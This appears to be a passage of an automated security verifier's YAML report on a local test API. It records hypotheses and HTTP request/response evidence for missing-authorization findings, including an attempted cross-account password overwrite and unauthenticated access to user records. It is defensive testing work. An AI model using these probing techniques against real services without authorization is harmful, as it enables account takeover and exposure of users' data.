+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: 'The access-control proof requires the owner to create a test record
+    (new user account) via an evidenced write route before the password-change proof
+    can be executed, since the finding''s PUT /users/v1/{username}/password write
+    must not name an existing account in its path. No evidenced route for creating
+    a new user account was found in the recorded steps: the register_user handler
+    was read via read_source, but derive_request refused the POST /users/v1/register
+    derivation because no prior recorded request (http_request or source-evidenced
+    link/form call) demonstrated that path being hit, only the handler definition.
+    Direct PUT requests to existing account usernames (account-1) were refused by
+    the controller as naming an existing record in the path without an accepted change
+    plan tied to a freshly created owner record. Without a way to create a new account
+    to serve as the plan''s test resource, the owner/change proof sequence (create
+    -> read -> cross-account change -> re-read) cannot be executed within the tool
+    constraints. This is a missing prerequisite (no evidenced account-creation route
+    reachable for this finding), not evidence against the vulnerability''s existence
+    in source.'
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - Source at api_views/users.py around register_user shows a vuln-mode branch selecting
+    admin flag from user input, and the update_password handler area (line 187) was
+    not directly read but is cited as evidence by the finding.
+  - No http_request in the recorded steps ever hit /users/v1/register, so derive_request
+    lacked the evidence base needed to authorize that path for a preparation write.
+  limits_hit: null
+  evidence: []
+  poc: null
+  planning:
+  - step: 2
+    path: /users/v1/:username/password
+    hypothesis: A valid token of account-1 can overwrite account-2's password via
+      PUT /users/v1/{username}/password using the path username rather than the token
+      subject.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-010-7527e8afc59bd906
+  technical_review:
+    status: clear
+    rounds: 0
+    reviews: 1
+    inspected_steps: []
+    reason: No unresolved technical objections in the reviewed attempts.
+    issues: []
+    observations:
+    - step: 3
+      status: observed
+      review: 1
+      summary: Controller refused direct PUT to an existing account's password path,
+        requiring a change-plan-created test record instead of naming an existing
+        account.
+    - step: 8
+      status: observed
+      review: 1
+      summary: derive_request refused to synthesize a POST /users/v1/register call
+        because no prior recorded request demonstrated that route being hit, only
+        the handler source was read.
+    - step: 4
+      status: open
+      review: 1
+      summary: Whether the vulnerable env flag is active at runtime remains unconfirmed;
+        the test could not reach the cross-account password-write effect to observe
+        this.
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  request_sources:
+  - analyzer-variant
+  timing:
+    started: '2026-12-24T09:09:04.545630Z'
+    finished: '2026-12-24T09:11:41.519604Z'
+  readiness: conditional
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+  confirmed_in_code: true
+- result_id: VF-020
+  finding_ref:
+    id: T-009
+    match_key: api_views/users.py|CWE-862
+    instance: api_views/users.py:25
+    title: User listings served without authentication — api_views/users.py:25
+    cwe: CWE-862
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: null
+  rationale: step budget exhausted without a verdict
+  proof: null
+  identities_used: []
+  state_changes: []
+  deviation: null
+  observations:
+  - 'Prerequisite read: GET /users/v1, a request this finding''s test needed but the
+    assessment does not name (VER-047).'
+  limits_hit: attempts
+  evidence:
+  - kind: har
+    path: evidence/T-009-poc.har
+    redacted: true
+    sha256: 94788a9b59b9290955cfabe13d56a99c9b234f79e3f574e01e2b87258a11686e
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-009-user-listings-served-without-authentication-http-1.png
+    sha256: 0262601b213b1beedc35c9608ff18255805249a9b8f9494e4835c5615ca4eb85
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 1
+    composed_by: verifier
+  poc:
+    file: evidence/T-009-poc.har
+    steps:
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/users/v1 as anonymous → 200, 236
+        bytes
+      decisive: false
+    - step: 12
+      line: http_request GET http://127.0.0.1:32768/users/v1 as account-1 → 200, 236
+        bytes
+      decisive: false
+    shown: []
+  planning: []
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-009
+  technical_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    inspected_steps: []
+    reason: No proposed conclusion was reviewed.
+    issues: []
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  request_sources: []
+  timing:
+    started: '2026-12-24T09:11:41.521111Z'
+    finished: '2026-12-24T09:13:36.264656Z'
+  readiness: uncertain
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
+- result_id: VF-021
+  finding_ref:
+    id: T-017
+    match_key: api_views/users.py|CWE-862
+    instance: api_views/users.py:46
+    title: User details exposed without authentication — api_views/users.py:46
+    cwe: CWE-862
+    variant: null
+    variant_digest: null
+  class: access-control
+  eligibility:
+    status: dynamic
+    reason: 'proof: cross-identity-contrast'
+  verdict: inconclusive
+  confidence: low
+  rationale: Access observed; technical QA left the expected restriction unresolved.
+  proof:
+    checked: false
+    contract: 3
+    steps:
+    - 13
+    - 14
+    - 15
+    - 16
+    - 17
+    kind: access-control
+    form: comparison-without-credentials
+    tested_path: /users/v1/admin
+    variant: null
+    hypothesis: GET /users/v1/{username} returns the full user record without any
+      authentication token, identical to what a signed-in or privileged account would
+      get, confirming CWE-862.
+    observation_pointer: null
+    scope: cited requests only; the access comparison and its expected restriction
+      are recorded separately
+    access_restriction:
+      source: assumed by the Verifier for finding T-017; no rule was declared for
+        the request
+      restriction: The request requires a signed-in account.
+      assumed: true
+      path: /users/v1/admin
+      method: GET
+      allowed_roles:
+      - account-1
+      denied_roles:
+      - anonymous
+    observed_access: true
+    missing:
+    - unresolved technical objection to the intended access restriction
+  identities_used:
+  - account-1
+  - account-2
+  - admin-1
+  - anonymous
+  state_changes: []
+  deviation: null
+  observations:
+  - Response body content was withheld in the recorded evidence; verdict rests on
+    matching status/length across identities and the control's 404 for a nonexistent
+    user.
+  - 'Prerequisite read: GET /users/v1/admin, a request this finding''s test needed
+    but the assessment does not name (VER-047).'
+  - 'Experiment without proof: without credentials: the request as admin-1 was not
+    answered with content; with the privileged account: the privileged account''s
+    request was not answered with content'
+  - 'Experiment proof held: steps 13, 14, 15, 16, 17'
+  limits_hit: null
+  evidence:
+  - kind: exchange
+    path: evidence/T-017-exchanges.json
+    redacted: true
+    sha256: fac6220c90668b869c8c14184c1035f930e835204e56ede9f3d7294a278515b4
+  - kind: har
+    path: evidence/T-017-poc.har
+    redacted: true
+    sha256: 9e0b9845a63211211937c13b52dc22b1006e2a0936a7912725d8a202119eba8a
+    note: may show target data; review before sharing
+  - kind: screenshot
+    path: evidence/T-017-user-details-exposed-without-authentication-http-1.png
+    sha256: cc67bd78bdf35b9d49feb2aba13be70df94604af1cb0dfb98785f114afea151c
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: verifier
+    overview: true
+  - kind: screenshot
+    path: evidence/T-017-user-details-exposed-without-authentication-http-2.png
+    sha256: deb83cb7487fcf74ee3bcea1d2c6f6a2f25412a55e8dddd31f4e024471ff370b
+    redacted: true
+    note: may show target data; review before sharing
+    marked: 0
+    composed_by: test-agent
+    reviewable: true
+  poc:
+    file: evidence/T-017-poc.har
+    steps:
+    - step: 2
+      line: http_request GET http://127.0.0.1:32768/users/v1/account-1 as admin-1
+        → 404, 48 bytes
+      decisive: false
+    - step: 3
+      line: http_request GET http://127.0.0.1:32768/users/v1/account-1 as account-1
+        → 404, 48 bytes
+      decisive: false
+    - step: 4
+      line: http_request GET http://127.0.0.1:32768/users/v1/account-1 as account-2
+        → 404, 48 bytes
+      decisive: false
+    - step: 5
+      line: http_request GET http://127.0.0.1:32768/users/v1/account-1 as anonymous
+        → 404, 48 bytes
+      decisive: false
+    - step: 6
+      line: http_request GET http://127.0.0.1:32768/users/v1/vrf4791c57932ecf592 as
+        anonymous → 404, 48 bytes
+      decisive: false
+    - step: 10
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin as anonymous →
+        200, 48 bytes
+      decisive: false
+    - step: 13
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin as admin-1 → 200,
+        48 bytes
+      decisive: true
+    - step: 14
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin as account-1 →
+        200, 48 bytes
+      decisive: true
+    - step: 15
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin as account-2 →
+        200, 48 bytes
+      decisive: true
+    - step: 16
+      line: http_request GET http://127.0.0.1:32768/users/v1/admin as anonymous →
+        200, 48 bytes
+      decisive: true
+    - step: 17
+      line: http_request GET http://127.0.0.1:32768/users/v1/vrf4791c579f6e6d88a as
+        anonymous → 404, 48 bytes
+      decisive: true
+    shown:
+    - step: 16
+      request: 'GET /users/v1/admin HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:14:29 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        {"username": "admin", "email": "admin@mail.com"}'
+      role: attack
+      role_label: Unauthenticated GET to /users/v1/admin
+      request_excerpt: GET /users/v1/admin HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+        content-type: application/json'
+      facts: []
+    - step: 13
+      request: 'GET /users/v1/admin HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity admin-1]
+
+        cookie: [identity admin-1]
+
+
+        '
+      elapsed_ms: 3
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:14:29 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 48 bytes]'
+      role: control
+      role_label: Same GET as privileged admin-1 account, status 200 (identical)
+      request_excerpt: GET /users/v1/admin HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 14
+      request: 'GET /users/v1/admin HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-1]
+
+        cookie: [identity account-1]
+
+
+        '
+      elapsed_ms: 3
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:14:29 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 48 bytes]'
+      role: control
+      role_label: Same GET as normal account-1, status 200 (identical)
+      request_excerpt: GET /users/v1/admin HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 15
+      request: 'GET /users/v1/admin HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+        authorization: [identity account-2]
+
+        cookie: [identity account-2]
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 200 OK
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:14:29 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 48 bytes]'
+      role: control
+      role_label: Same GET as normal account-2, status 200 (identical)
+      request_excerpt: GET /users/v1/admin HTTP/1.1
+      response_excerpt: 'HTTP/1.1 200 OK
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    - step: 17
+      request: 'GET /users/v1/vrf4791c579f6e6d88a HTTP/1.1
+
+        host: 127.0.0.1:32768
+
+        accept: */*
+
+        accept-encoding: gzip, deflate
+
+        connection: keep-alive
+
+        user-agent: python-httpx/0.28.1
+
+
+        '
+      elapsed_ms: 4
+      response: 'HTTP/1.1 404 Not Found
+
+        server: Werkzeug/2.2.3 Python/3.11.15
+
+        date: Thu, 24 Dec 2026 09:14:30 GMT
+
+        content-type: application/json
+
+        content-length: 48
+
+        connection: close
+
+
+        [body not kept: compared in code only (VER-057), 48 bytes]'
+      role: control
+      role_label: Unauthenticated GET to a random nonexistent username returns 404,
+        ruling out a blanket 200 response
+      request_excerpt: GET /users/v1/vrf4791c579f6e6d88a HTTP/1.1
+      response_excerpt: 'HTTP/1.1 404 Not Found
+
+
+        [body not kept: compared in code only (VER-057)]'
+      facts: []
+    presentation:
+      composed_by: test-agent
+      summary: An unauthenticated GET to /users/v1/admin returned the full user profile
+        (username and email) with HTTP 200, identical to what signed-in normal and
+        privileged accounts received for the same path, while a random nonexistent
+        username returned 404. This confirms the endpoint exposes user records to
+        anyone without requiring a login token.
+      left_out:
+      - the excerpt of step 16, which is not an exact quote from its recorded answer
+    why:
+      lead: Missing authorization not confirmed, although without a login, GET /users/v1/admin
+        returns the same answer as for account-1.
+      checks:
+      - ok: true
+        name: Access shown
+        text: without login got the answer of step 14, identical as compared in code
+          (step 16).
+      - ok: true
+        name: Control
+        text: 'random path next to it, without login: 404 (step 17), so the target
+          does not answer every path alike.'
+      - ok: true
+        name: Rule
+        text: 'The request requires a signed-in account. Source: assumed by the Verifier
+          for finding T-017; no rule was declared for the request.'
+      closing: 'Inconclusive: the access is shown, but the verdict is not a confirmation.'
+  planning:
+  - step: 1
+    path: /users/v1/account-1
+    hypothesis: GET /users/v1/{username} returns full user record without any authentication
+      token, identical to what a signed-in account would get, confirming CWE-862.
+  - step: 12
+    path: /users/v1/admin
+    hypothesis: GET /users/v1/{username} returns the full user record without any
+      authentication token, identical to what a signed-in or privileged account would
+      get, confirming CWE-862.
+  evidence_review:
+    status: not-reviewed
+    rounds: 0
+    reviews: 0
+    visual_review: not-performed
+    images_reviewed: []
+    reason: 'Review not started: no confirmed variant to present.'
+    issues: []
+    presentations: []
+    variants:
+    - T-017
+  technical_review:
+    status: needs-attention
+    rounds: 1
+    reviews: 2
+    inspected_steps: []
+    reason: Technical objections remain; correction rounds or test steps are exhausted.
+    issues:
+    - code: public-resource
+      detail: The assumed 'signed-in required' restriction was never checked against
+        openapi3.yml, though source-read is available and this was raised in the prior
+        QA round. The architecture evidence (df-003) already labels this route as
+        'Unauthenticated-by-handler listing of users,' and code lacking token_validator
+        is exactly what the finding claims, not proof of intended restriction. The
+        response dismisses the spec question as irrelevant to the proof method rather
+        than resolving whether the operation is deliberately public, leaving the counter-hypothesis
+        unaddressed.
+      question: Can you run read_source on openapi3.yml for the GET /users/v1/{username}
+        path and report whether it declares a bearerAuth/security requirement or marks
+        the operation public, to settle whether the assumed restriction is contradicted
+        by the spec?
+    observations:
+    - step: 16
+      status: observed
+      review: 1
+      summary: Anonymous GET /users/v1/admin returns 200 with full user record (username,
+        email), identical to admin-1, account-1, and account-2 requests, establishing
+        no differentiation by credential status for this route.
+    - step: 9
+      status: observed
+      review: 1
+      summary: Source of get_by_username shows no token_validator call, confirming
+        the handler itself performs no authentication check, unlike me() which does
+        call token_validator.
+    - step: 8
+      status: open
+      review: 1
+      summary: The OpenAPI spec (openapi3.yml) declaring route-level security for
+        GET /users/v1/{username} was never read, leaving open whether this route is
+        intentionally public by design rather than a missed authorization check.
+    - step: 18
+      status: observed
+      review: 2
+      summary: Cross-identity comparison (admin-1, account-1, account-2, anonymous)
+        all received identical 200 body for /users/v1/admin, showing the handler applies
+        no authentication check at runtime.
+  selection_reason: null
+  target_location:
+    source_file: api_views/users.py
+    source_line: null
+  request_sources:
+  - assessment
+  timing:
+    started: '2026-12-24T09:13:36.266920Z'
+    finished: '2026-12-24T09:15:54.200606Z'
+  readiness: ready
+  scheduled: true
+  tested_build:
+    detected_build: null
+    build_match: unknown
+  retained: false
